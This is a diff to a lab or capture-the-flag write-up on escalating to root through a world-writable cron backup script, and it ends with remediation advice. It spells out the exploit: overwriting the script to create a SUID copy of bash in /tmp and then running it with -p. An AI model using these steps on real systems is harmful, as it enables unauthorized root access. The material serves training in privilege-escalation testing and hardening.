@@ -83,16 +83,20 @@ cat /etc/cron.d/lab-backup
 
 ls -la /opt/lab/bin/
 ```
+<img width="565" height="210" alt="image" src="https://github.com/user-attachments/assets/3457f13c-47bf-4ebc-89d3-0cc11774b685" />
+
 ## Exploitation
 ```
 cat > /opt/lab/bin/backup.sh <<'EOF'
 ```
-Expected Output:
+Write:
 ```
 #!/bin/bash
 cp /bin/bash /tmp/rootshell && chmod u+s /tmp/rootshell
 EOF
 ```
+<img width="490" height="72" alt="image" src="https://github.com/user-attachments/assets/7ec8829c-ac08-4a85-8aeb-da4c29564638" /><br>
+
 * `#!/bin/bash` - the shebang: the first line of every script, telling the system which interpreter runs it.
 * `cp /bin/bash /tmp/rootshell` - cp copies a file. Here it copies the system shell to /tmp/rootshell.
 * `chmod u+s /tmp/rootshell` - chmod changes permission bits; u+s sets the SUID bit for the owner. Because this script runs as root, the copy is owned by root with SUID - a shell anyone can run with root euid.
@@ -103,22 +107,11 @@ Wait for the scheculer - up to **5 minutes**
 /tmp/rootshell -p            # bash keeps euid 0 with -p
 id                           
 ```
-Expected Output:
-```
-uid=0(root) gid=0(root) groups=0(root)
-```
 * `-p` makes bash keep its privileged effective UID instead of dropping to your real user.
 * `id` prints `uid=0(root)`.
 
 ## Proof
-### id printing uid=0(root) means success 
-To leave evidence in a file instead of a shell, use the fire-and-forget payload `id > /tmp/pwned_1` in place of the `cp/chmod` line. Then verify ownership the same way you discovered the bug:
-```
-ls -la /tmp/pwned_1 /tmp/rootshell
-```
-**Submit a screenshot showing the command and last output of: `ss -plunt` 
-The last line of the output must show that you are root and your hostname is in the screenshot.**
-
+<img width="887" height="435" alt="image" src="https://github.com/user-attachments/assets/b019628a-bde4-4974-98f9-a3e546105275" />
 
 ### Remediation
 Never make root-owned scripts writable by others: scripts should be `0755` (owner write only), and script directories must be root-only writable (`0755`, owned by root). World-writable directories belong nowhere near anything root executes.
